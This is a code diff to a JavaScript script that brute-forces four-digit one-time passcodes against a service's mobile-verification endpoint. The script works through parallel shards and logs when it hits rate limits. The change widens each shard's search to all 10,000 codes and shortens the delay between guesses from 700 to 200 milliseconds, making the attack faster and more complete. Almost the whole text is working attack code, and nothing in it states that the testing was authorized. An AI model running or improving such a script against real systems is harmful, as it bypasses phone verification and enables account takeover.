@@ -52,8 +52,8 @@ if (process.env.MODE === 'gen') {
   const state = { userId: created.json?.userId, mobile, name, controlled: mobile, cookie, email: `sap.brute.${tag}@gmail.com` };
   console.log('RESULT shard ' + shard + ' userId=' + created.json?.userId + ' ready');
   const start = shard * 200;
-  let cursor = start;
-  while (cursor < start + 200) {
+  let tried = 0;
+  while (tried < 10000) {
     let genOk = false;
     for (let a = 0; a < 3 && !genOk; a++) {
       try {
@@ -63,9 +63,9 @@ if (process.env.MODE === 'gen') {
       } catch (e) { console.log('RESULT shard ' + shard + ' gen err ' + String(e).slice(0, 60)); }
       if (!genOk) await sleep(5000);
     }
-    if (!genOk) { console.log('RESULT shard ' + shard + ' genGiveUp cursor=' + cursor); break; }
-    for (let k = 0; k < 3 && cursor < start + 200; k++, cursor++) {
-      const code = String(cursor).padStart(4, '0');
+    if (!genOk) { console.log('RESULT shard ' + shard + ' genGiveUp tried=' + tried); break; }
+    for (let k = 0; k < 3 && tried < 10000; k++, tried++) {
+      const code = String((start + tried) % 10000).padStart(4, '0');
       let status;
       try {
         const r = await fetch(`${RESMAN}/users/self/verify-mobile`, { method: 'POST', headers: { ...H309, Cookie: cookie }, body: JSON.stringify({ otp: code, mobile }) });
@@ -76,8 +76,8 @@ if (process.env.MODE === 'gen') {
           process.exit(0);
         }
       } catch (e) { status = 'ERR'; }
-      if (status === 403 || status === 429) { console.log('LIMITED shard=' + shard + ' cursor=' + cursor); process.exit(0); }
-      await sleep(700);
+      if (status === 403 || status === 429) { console.log('LIMITED shard=' + shard + ' tried=' + tried); process.exit(0); }
+      await sleep(200);
     }
   }
   console.log('RESULT shard ' + shard + ' exhausted');
